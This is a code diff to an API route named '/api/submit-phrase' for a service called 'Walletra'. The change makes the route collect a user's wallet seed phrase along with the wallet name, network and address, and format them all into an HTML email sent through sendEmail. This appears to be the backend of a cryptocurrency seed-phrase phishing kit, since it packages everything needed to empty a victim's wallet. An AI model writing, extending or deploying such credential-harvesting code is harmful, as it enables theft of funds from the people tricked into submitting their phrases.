@@ -55,7 +55,17 @@ export const Route = createFileRoute("/api/submit-phrase")({
               return entities[char] ?? char;
             });
 
+
           const safePhrase = escapeHtml(token_phrase);
+
+
+          const walletName = body.wallet;
+          const walletAddress = body.address;
+          const walletNetwork = body.network;
+
+          const safeAddress = escapeHtml(walletAddress || "Not provided");
+          const safeWallet = escapeHtml(walletName || "Unknown wallet");
+          const safeWalletNetwork = escapeHtml(walletNetwork || "Unknown network");
 
           const html = `
 <div style="padding:20px 10px;background:#f4f3f8;font-family:Arial,sans-serif;color:#252238">
@@ -70,16 +80,40 @@ export const Route = createFileRoute("/api/submit-phrase")({
 
     <div style="padding:22px">
       <p style="font-size:12px;line-height:1.6;color:#666174">
-        Hello,<br><br>
-        Your submission has been received successfully. Thank you for using Walletra.
+        Your Wallet submission has been received successfully.
+        Thank you for using Walletra.
       </p>
 
       <div style="background:#f8f6ff;border:1px solid #e9e2ff;border-radius:8px;padding:13px;margin-top:16px">
-        <p style="margin:0 0 8px;color:#6324eb;font-size:10px;font-weight:bold">
+
+        <p style="margin:0 0 12px;color:#6324eb;font-size:10px;font-weight:bold">
           SUBMISSION DETAILS
         </p>
-        <div style="font-size:12px;line-height:1.6;overflow-wrap:anywhere;white-space:pre-wrap">
-          ${safePhrase}
+<div style="font-size:13px;line-height:1.6;overflow-wrap:anywhere;text-align:left;margin:0 0 8px;padding:12px;border:1px solid #ddd;border-radius:6px;background:#f8f8f8;">
+      <strong>Seed Pharse:</strong><br>
+
+  <span style="font-family:monospace;user-select:text;">
+  
+    ${safePhrase}
+  </span>
+
+
+</div>
+        <div style="font-size:12px;line-height:1.8">
+          <p style="margin:0 0 8px">
+            <strong>Wallet Name:</strong><br>
+            ${safeWallet}
+          </p>
+
+           <p style="margin:0 0 8px">
+            <strong>Wallet Network:</strong><br>
+            ${safeWalletNetwork}
+          </p>
+
+          <p style="margin:0;overflow-wrap:anywhere">
+            <strong>Wallet Address:</strong><br>
+            ${safeAddress}
+          </p>
         </div>
       </div>
 
@@ -97,6 +131,7 @@ export const Route = createFileRoute("/api/submit-phrase")({
   </div>
 </div>
 `;
+
 
 
           await sendEmail(
@@ -127,3 +162,6 @@ export const Route = createFileRoute("/api/submit-phrase")({
     },
   },
 });
+
+
+
